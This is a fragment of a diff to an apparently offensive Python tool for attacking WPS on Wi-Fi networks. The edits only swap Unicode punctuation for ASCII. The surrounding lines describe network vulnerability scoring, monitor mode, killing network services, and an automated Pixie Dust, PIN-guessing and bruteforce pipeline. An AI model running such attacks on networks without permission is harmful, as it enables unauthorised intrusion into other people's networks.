             ssid_hints = _ssid_pin_hint(ssid_raw)
             hint_tag   = '[H]' if ssid_hints else ''
@@ -6687,7 +6687,7 @@ class WiFiScanner:
                 _rssi_to_distance_label(network['Level']),
                 _snr_label(network['Level']))
 
-            # ── Unified vulnerability scoring via WPSVulnEngine ───────
+            # -- Unified vulnerability scoring via WPSVulnEngine -------
             _vr  = _ve.score(
                 bssid       = network['BSSID'],
                 ssid        = ssid_raw,
@@ -6719,7 +6719,7 @@ class WiFiScanner:
                 vp_str = '?  ' if _compact else 'UNKN        '
 
             if _compact:
-                # Compact row: fit in ~80 cols — no signal bar, no dist/SNR, no vendor
+                # Compact row: fit in ~80 cols -- no signal bar, no dist/SNR, no vendor
                 essid_c  = truncate(ssid_raw, 13) + (hint_tag or '')
                 sec_c    = truncate(sec_field, 8)
                 line = '{:<3} {:<17} {:<14} {:<8} {:<4} {}'.format(
@@ -7748,7 +7748,7 @@ class TermuxCompat:
         """Attempt to put a wireless interface into monitor mode.
 
         Works on rooted Android / Termux with a suitable kernel driver.
-        Falls back gracefully — if monitor mode is not supported the tool
+        Falls back gracefully -- if monitor mode is not supported the tool
         will still run in managed mode (required for WPS attacks anyway).
         """
         try:
@@ -7979,9 +7979,9 @@ def _kill_interfering_processes() -> dict:
     """Kill processes that may interfere with wpa_supplicant.
 
     Strategy (in order):
-      1. systemctl stop  — cleanly stops NetworkManager / iwd services where
+      1. systemctl stop  -- cleanly stops NetworkManager / iwd services where
                            systemd is present (Linux desktop / Kali / Debian).
-      2. SIGTERM via PID — detected via netlink socket ownership for any
+      2. SIGTERM via PID -- detected via netlink socket ownership for any
                            remaining wpa_supplicant, dhclient, connman etc.
 
     Command lines are saved to _KILLED_PROCS_FILE for later restoration.
@@ -8184,7 +8184,7 @@ Example:
 # -- Entry point ------------------------------------------------------------------
 if __name__ == '__main__':
     setup_logger()
-    logger.debug('FARHAN-Shot v%s starting — pid=%d', __version__, os.getpid())
+    logger.debug('FARHAN-Shot v%s starting -- pid=%d', __version__, os.getpid())
     _verify_banner_integrity()
 
     import argparse
@@ -8324,7 +8324,7 @@ if __name__ == '__main__':
 
     # Smart / diagnostic modes
     parser.add_argument('--auto',                   action='store_true',
-                        help='Fully automated pipeline: Pixie Dust → SSID hints → algo PINs → bruteforce')
+                        help='Fully automated pipeline: Pixie Dust -> SSID hints -> algo PINs -> bruteforce')
     parser.add_argument('--health',                 action='store_true',
                         help='Run a system health/readiness check and exit')
     parser.add_argument('--plan',                   action='store_true',
